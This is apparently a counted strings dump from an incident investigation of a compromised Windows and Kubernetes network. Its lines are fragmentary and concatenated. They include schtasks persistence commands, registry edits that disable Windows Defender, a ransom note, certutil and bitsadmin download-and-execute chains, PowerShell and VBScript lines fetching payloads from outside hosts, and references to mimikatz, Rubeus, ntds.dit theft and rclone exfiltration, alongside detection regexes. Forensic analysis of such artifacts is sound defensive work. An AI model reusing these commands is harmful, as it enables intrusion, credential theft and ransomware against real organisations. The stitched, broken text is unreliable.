+      2 schtasks /create /tn folder /tr d:\folder.exe /sc minute /mo 1 /fattrib -h -s d:\autorun.infcopy d:\folder.exe c:\for /r \ %%a in (folder.exe) do copy "d:\folder.exe" %%a
+      2 ="schtasks/create/tn""&$taskname&""/tr""&$taskexe&""/scminute/mo10/f"
+      2 schtasks /Create /SC ONLOGON /RL HIGHEST /F /TN "SysCore" /TRreg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /freg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Features" /v TamperProtection /t REG_DWORD /d 0 /fFiles encrypted! Read C:\README_DECRYPT.txtSOFTWARE\Sandbox\Trojan:Win64/Dacic.AHA!MTB
+      2 schtasks /Create /SC once /TN drogon /RU SYSTEM /TRs
+      2 ');schtasks /create /SC ONCE /TN 
+      2 schtasks /Create /SC MINUTE /TNs
+      2  schtasks/create/scminute/mo61/f/tn%
+      2 !&schtasks /Create /SC MINUTE /MO 15 /TNs
+      2 schtasks/create/scminute/mo
+      2 schtasks /create /sc daily /st %02d:%02d /fX:\luapower\csrc\luajit\src\src"
+      2 schtasks/create/f/tn""/5""/tr""shutdown/r/f/t0""/sconce/st"&$timen,@scriptdir,@sw_hide)
+      2 schtasks /create /f /tn "
+      2 schtasks /create /f /sc onlogon /rl highest /tns
+      2 ?"&schtasks/create/
+      2 <schtasks /create
+      2 schtasks/create
+      2     & schtasks /change /TN "\"o
+      2 schtasks /change /tn "360update" /disable > nul 2>&1s
+      2 schtasks /change /tn "
+      2 	schtasks/c0(
+      2 ?"&schtasks/
+      2 ,schtasks
+      2 && schtasks
+      2  schtasks/
+      2 	'schtasks/
+      2 schoolsdataarchive\rclone.exe
+      2 	Scheduled"HSuccessfully assigned payments/settlement-engine-29941335-xn92p to k8s02*
+      2 ^%s*"?certutil
+      2 s\bluetool""/tr""powershell-epbypass-<REDACTED-B64>""/f&schtasks/create/rusystem/scminute/mo10/st07:05:00/
+      2 SawCompletedJob"BSaw completed job: settlement-engine-29941275, condition: Complete*
+      2 SawCompletedJob"BSaw completed job: settlement-engine-29941035, condition: Complete*
+      2 rU!#SCPT:rclone_pcloud.A
+      2  /run/updater.exe%temp%/updater.exe",0,false)wscript.sleep300000cmds=wshshell.run("bitsadmin/cancelamijob",0,false)setwshshell=nothing
+      2 RuntimeAndAgent/Plugins/Microsoft.Azure.AzureDefenderForServers.MDE.Windows/1.0.21.0/Bootstrap-2026.12.06T23.58.46.9911506Z.logPK
+      2 ?.run"schtasks/create/tn""windowsupdatetask""/tr""wscript.exe//b
+      2 .run("schtasks/create/tn
+      2 RUN ( @COMSPEC & " /c schtasks /create /tn " &R
+      2 Run "certutil.exe -urlcache -split -f " + 
+      2 .run("certutil -encodehex ".
+      2 .run("bitsadmin
+      2 Rubeus.PSUyO
+      2 !RubeusPKINIT1?
+      2 !Rubeus!MTBQrLMSIL/Cryptolocker.SU59|=
+      2 Rubeus!MTB
+      2 Rubeus!MSR
+      2 RubeusMain
+      2 Rubeus!AMTB
+      2 !Rubeus
+      2 rP.agenticir.si/controlM
+      2 root\":\"C:\\\\CorpData\\\\Treasury\\\\DecemberSettlements-2026\",\"owner\":\"MIZAN\\\\r.cruz\",\"synthetic_only\":true,\"live_accounts_
+      2 RKcertutil.exe -decodec
+      2 RF|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-30.csv|449|2026-12-04
+      2 RF|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-29.csv|450|2026-12-04
+      2 RF|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-28.csv|451|2026-12-04
+      2 RF|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-27.csv|445|2026-12-04
+      2 RF|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-26.csv|447|2026-12-04
+      2 RF|C:\CorpData\Treasury\Settlements\s
+      2 rexecute)ocmd.exec"cmd/ccertutil-decodehexc:\qarantine\oasdlfpa.txtc:\qarantine\1.xls&certutil-decodec:\qarantine\1.xlsc:\qarantine\2.txt&rundll32c:\qarantine\2.txt,dllregisterserver&exit
+      2   Renzon Cruz (admin) | adm.r.cruzFO
+      2 remove_DownloadStringCompleted
+      2 Relative Target Name:	Settlements
+      2 -/registry/services/specs/kube-system/kube-dns
+      2 </registry/serviceaccounts/kube-system/statefulset-controller
+      2 >/registry/serviceaccounts/kube-system/service-cidrs-controller
+      2 @/registry/serviceaccounts/kube-system/service-account-controller
+      2 </registry/serviceaccounts/kube-system/root-ca-cert-publisher
+      2 >/registry/serviceaccounts/kube-system/resourcequota-controller
+      2 ?/registry/serviceaccounts/kube-system/resource-claim-controller
+      2 </registry/serviceaccounts/kube-system/replication-controller
+      2 >/registry/serviceaccounts/kube-system/pv-protection-controller
+      2 ?/registry/serviceaccounts/kube-system/pvc-protection-controller
+      2 >/registry/serviceaccounts/kube-system/persistent-volume-binder
+      2 :/registry/serviceaccounts/kube-system/namespace-controller
+      2 ?/registry/serviceaccounts/kube-system/horizontal-pod-autoscaler
+      2 >/registry/serviceaccounts/kube-system/endpointslice-controller
+      2 ;/registry/serviceaccounts/kube-system/disruption-controller
+      2 ;/registry/serviceaccounts/kube-system/deployment-controller
+      2 -/registry/serviceaccounts/kube-system/coredns
+      2 </registry/serviceaccounts/kube-system/certificate-controller
+      2 =/registry/serviceaccounts/kube-system/attachdetach-controller
+      2 */registry/secrets/payments/settlement-bank
+      2 )/registry/secrets/kube-system/k3s-serving
+      2 ;/registry/roles/kube-system/system:controller:token-cleaner
+      2 </registry/roles/kube-system/system:controller:cloud-provider
+      2 >/registry/roles/kube-system/system:controller:bootstrap-signer
+      2 =/registry/rolebindings/kube-system/metrics-server-auth-reader
+      2 ;/registry/replicasets/kube-system/metrics-server-7ff696777f
+      2 :/registry/pods/kube-system/metrics-
+      2  /registry/namespaces/kube-system
+      2 %/registry/leases/kube-system/k3s-e
+      2 :/registry/k3s.cattle.io/addons/kube-system/resource-reader
+      2 =/registry/k3s.cattle.io/addons/kube-system/metrics-apiservice
+      2 ./registry/k3s.cattle.io/addons/kube-system/ccm
+      2 ?/registry/helm.cattle.io/helmcharts/kube-system/gateway-api-crd
+      2 </registry/events/payments/settlement-engine.18ee61233214d4ce
+      2 </registry/events/payments/settlement-engine.18ee5ddcf2dfac97
+      2 ,/registry/configmaps/kube-system/cluster-dns
+      2 >/registry/configmaps/kube-system/chart-content-gateway-api-crd
+      2 >/registry/clusterrolebindings/helm-kube-system-gateway-api-crd
+      2   - regex: '^(rclone)/v(\d+)\.(\d+)'
+      2 |reg\.exe|regedit|sc\.exe|schtasks|wmic|"9
+      2 |regedit.exe|hh.exe|winhlp32.exe|bfsvc.exe|splwow64.exe|helppane.exe|svchost.exe|reg.exe|dllhost.exe|regsvr32.exe|userinit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc
+      2 reg add "hkcu\software\microsoft\windows\currentversion\run" /v "microsoft update" /t reg_sz /f /d "schtasks /run /tnr
+      2 ><REDACTED-B64>	X$2139911777u
+      2 =<REDACTED-B64>"X
+      2 <REDACTED-B64>>"%userprofile%\links\document.dat"&start/mincertutil-decode"%userprofile%\links\document.dat""%userprofile%\links\document.jse"&<REDACTED-B64>_sz/d"%userprofile%\links\document.jse"/f
+      2 <REDACTED-B64>>"%temp%\encoded.txt"&&certutil-f-decode"%temp%\encoded.txt""%temp%\cmd.bat"&&del"%temp%\encoded.txt"&&"%temp%\cmd.bat"&&del"%temp%\cmd.bat""
+      2 <REDACTED-B64>|C:\CorpData\Treasury\Safeguarding_Statement_Nov2026.pdf|982
+      2 <REDACTED-B64>.2910.1991141499.260
+      2 <REDACTED-B64>":125256662263.76505}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":194,"max":1878553309300,"mean":96449873156.70103,"median":31030459900,"min":876585400,"p75":105302035650,"p95":327844607150,"p99":12476531
+      2 }<REDACTED-B64>	
+      2 <REDACTED-B64>"
+      2 <REDACTED-B64> 
+      2 <<REDACTED-B64>
+      2 rea*MVPfor %s: %wkube-system&
+      2 r)docertutil-encode"%%~a""%%~na.cruel
+      2 rclone.org
+      2 QzSelect * from Win32_ProcessS
+      2 qt-(?:urlcache|decode)|bitsadmin
+      2 Q/registry/serviceaccounts/kube-system/validatingadmissionpolicy-status-controller
+      2 Q/registry/rolebindings/kube-system/system::leader-locking-kube-controller-manager
+      2 Qr C.087597c801d381c0: Connected to https://velociraptor-client.agenticir.si/reader
+      2 qpremeta\.json$prospectorsotel.signal{datapoint}UNKNOWN OP!LambdaArrowevent_indexGeoIP2-City%w type: %skube-system{
+      2 QPaths to a kubeconfig. Only required if out-of-cluster.add_cloud_metadata: hosting1
+      2 QLWmiForceFWMiniDump: [BEGIN] 
+      2 *** QLMDStartFWMiniDump: *** Template Checksum OK
+      2 *** QLMDStartFWMiniDump: *** Template Checksum BAD, %x!
+      2 *** QLMDStartFWMiniDump: *** Template Checksum BAD!
+      2 QLMDStartFWMiniDump: table type is NOT MD_FW_TLHDR type!
+      2 QLMDStartFWMiniDump: STARTS!
+      2 QLMDStartFWMiniDump: No Master Template!
+      2 QLMDStartFWMiniDump: could not allocate template_size buffer
+      2 QLMDStartFWMiniDump: could not allocate pFWDumpBuffer buffer
+      2 QLMDsetupforMiniDump: EXIT
+      2 QLMDsetupforMiniDump: ENTER
+      2 QLMDsetupforMiniDump: could not query template size
+      2 QLMDsetupforMiniDump: could not pull template from FW
+      2 QLMDsetupforMiniDump: could not allocate template_size buffer
+      2 QLMDGetFWMiniDump: fwdump will be overwritten
+      2 QLMDContinueFWMiniDump: Enters!
+      2 QLMDContinueFWMiniDump: Continues!
+      2 QLMDContinueFWMiniDump: Completes!
+      2 QLINTGetMiniDump: there is no memory allocated or mini dump doesn't exist
+      2 QLINTGetMiniDump: return template buffer size, template_size=0x%x
+      2 QLINTGetMiniDump: return dump data buffer size, FWDumpSize=0x%x
+      2 QLINTGetMiniDump: mini dump is disabled
+      2 QLINTGetMiniDump: IN DataLen=0x%x Offset=0x%x template_size=0x%x FWDumpSize=0x%x
+      2 QLINTGetMiniDump: fw dump is still in progress
+      2 QLINTGetMiniDump: (2) Offset=0x%x is out of range, template_size=0x%x
+      2 QLINTGetMiniDump:(2) invalid BufferType=%d
+      2 QLINTGetMiniDump: (1) Offset=0x%x is out of range, template_size=0x%x
+      2 QLINTGetMiniDump: (1) invalid BufferType=%d
+      2 PTEL:PWS:Win64/ChromeKatzMiniDump.A
+      2 PS>TerminatingError(Invoke-WebRequest): "The response content cannot be parsed because the Internet Explorer engine is not available, orF.
+      2 `PS>TerminatingError(Invoke-WebRequest): "The remote server returned an error: (403) Forbidden."
+      2 ,PSEXESVC.exe'0k
+      2 Pschtasks.exe|dvdupgrd-q
+      2 Pschtasks.exe/delete/
+      2 pschtasks/create/scminute/mo30/f/tnie_cash
+      2 P schtasks/
+      2 ,p: ROOT\cimv2\Win32_Process.
+      2 :\programData\rclone.exeN
+      2 \programdata\microsoft\azurewatson\.\procdump\x..\procdump.*.exe
+      2 process call create "cmd.exe /c schtasks /Create /F /RU System /SC ONLOGON 
+      2 process call create "cmd.exe /c schtasks /Create /F 
+      2 @ProcDump,procdump6
+      2 procdump.log
+      2 ppolestar/superclone/component
+      2 powershell_reflective_mimikatzpowerkatz.dllk
+      2 powershell_reflective_mimikatz
+      2 powershell Invoke-WebRequest p
+      2 }!!powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Enccmd.exe /c schtasks /create /tn WindowsUpdate /tr
+      2 ("powershell.exeInvoke-WebRequest 
+      2 powershell -Command "Invoke-WebRequest -Uri https://kddi12.oss-ap-southeast-1.aliyuncs.com/uploads/20260215/
+      2 Poshell.run"bitsadmin/
+      2 pods/payments/settlement-engine-29941335-xn92p
+      2 P\MiniDumpAuxiliaryDll
+      2 	pLua:PeOriginalName!rclone.exe
+      2 p/leases/kube-system/apiserver-frfkty2vhkusdgkrjt5sw2bzyi
+      2 \\.\pipe\mimikatztoken::elevateVirTool:Win64/CobaltStrike.D
+      2 phs=%random%%random%"call:xsxfoamtcdgoto:eof:xsxfoamtcdset"xmbqjlqk=%systemroot%\system32\certutil.exe"call:vxvtnaylkzgoto:eof:vxvtnaylkzset"dzmgajdu=%znxhpytp%\%kmqbvphs%.b64
+      2 .php"&schtasks/create/f/tr"'%tmp%\
+      2 .php"probe="c:\programdata\zz9911probe
+      2 \PeInternalName!bitsadminB
+      2 Pd.agenticir.si/reader after2
+      2 P+D3f9911173070eac1t-
+      2 	p`ContinueFWMiniDump: Enter6{:
+      2 >Pcf619934b9911021
+      2 pandenvironmentstrings("%temp%")dest=tempdir&"\"&int(rnd*999999)&".msi"'usecertutil(windowscertificateutility)certcmd="certutil-urlcache-split-f"""&url&""""""&dest&""""shell.runcertcmd,0,truewscript.sleep5000shell.run"msiexec/i"""&dest&"""/qn/norestart",0,falsewscript.sleep10000
+      2 P.agenticir.si/reader
+      2 	P.agenticir.si/control] (
+      2 	"P.agenticir.si/
+      2 .p999evMIZAN\adm.r.cruz.em"
+      2 p999":5409139095300,"stddev":2698505552500}},"received_events_count":{"histogram":{"count":3,"max":4,"mean":3.3333333333333335,"median":4,"min":2,"p75":4,"p95":4,"p99":4,"p999":4,"stddev":0.9428090415820634}},"source_lag_time":{"histogram":{"count":10,"max":1639907670000,"mean":332538876530,"median":580015400,"min":437659000,"p75":426073733625,"p95":1639907670000,"p99":1639907670000,"p999":1639907
+      2 p99911F 
+      2 P990991126032965688584
+      2 ,P740991104923059615275zT
+      2 P33.83358220991179}},"
+      2 	P0adm.r.cruz
+      2 P0.9758029299119199}},
+      2 oQexec(compile(_z.decompress(_b.b85decode(_BLOB)).decode('utf-8')<REDACTED-B64>-NoProfile--<REDACTED-B64>!#HSTR:Trojan:MSIL/AgentTesla.SMQ7!MTB
+      2 OpLoadConstOpLoadFieldunsubscribearlastitemsBITFIELD_ROminmatchlenMASTERDOWN NOREPLICAS pexpiretimeHEXPIRETIMEJSON.ARRLENJSON.ARRPOPJSON.FORGETJSON.OBJLENJSON.STRLENJSON.TOGGLEBF.SCANDUMPCF.SCANDUMPCF.INSERTNXTOPK.INCRBYTDIGEST.ADDTDIGEST.CDFCOMPRESSIONTDIGEST.MAXTDIGEST.MINshardnumsublibrarynameFT.ALIASADDFT.ALIASDELFT.DICTDUMPFIRST_VALUESCORE_FIELDINITIAL_CAPglobal_idleindex_<REDACTED-B64>.REVRA
+      2 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\#
+      2 onecoreuap\admin\enterprisemgmt\dmcertutils\lib\dmcertutils.cpp
+      2 OnDownloadStringCompleted
+      2 OnClipboardChangeschtasks /create /tn System\SystemDone
+      2 oMf49adad4-576c-4c07-9911-90f4b9058d92f
+      2 !#OFN:schtasks.exe
+      2 !#OFN:rclone.exe
+      2 oe.schtasks /create /sc minute /mo 20 /tn "test1" /trs
+      2 objws.Run CommandMoveTo, 0, Trueobjws.Run cermoveComand, 0, Trueobjws.Run certutilComand & AllUsersProfile & 
+      2 = objWMIService.Get("Win32_Process")Ransom:Win32/Mole.PA!MTB
+      2 ObjectPath=\"Win32_Process\" AND 	<
+      2 o$adm.r.cruz
+      2 ;Nz/c schtasks /Create /TN "WinUpdateSvc" /TR/
+      2 >nulbitsadmin/cancel
+      2 ntstrings("%temp%")&"\zz9911.ps1"setx=createobject("msxml2.xmlhttp")x.open"get","https://deutz-diagnose.de/zz9911b/
+      2 \ntdsutil.exe
+      2 ntds.dit
+      2 nschtasks /create /tn "microstartapp" /tr "%s" /sc onlogon /rl highest /fs
+      2 n[<REDACTED-B64>\nusers:\n- name: k.haddad\n  user:\n    client-certificate-data: <REDACTED-B64>\n    client-key-data: <REDACTED-B64>\ncontexts:\n- name: mizan-core-admin\n  context: {cluster: mizan-core, user: k.haddad}\ncurrent-context: mizan-core-admin\n===KCFG2\n===SHARES\n\nName     Path                \n----     ----                \nADMIN$   C:\\Windows          \nBackups$ C:\\CorpData\\Bac
+      2 no refresh token found - run `rclone config reconnect`oauth2/google:
+      2 nfo","@timestamp":"2026-12-06T21:10:06.474Z","message":"Non-zero metrics in the last 30s","otelcol.component.id":"metricbeatreceiver/_agent-component/beat/metrics-monitoring","otelcol.component.kind":"receiver","component":{"binary":"metricbeat","dataset":"elastic_agent.metricbeat","id":"beat/metrics-monitoring","type":"beat/metrics"},"monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"
+      2     "New-Service",
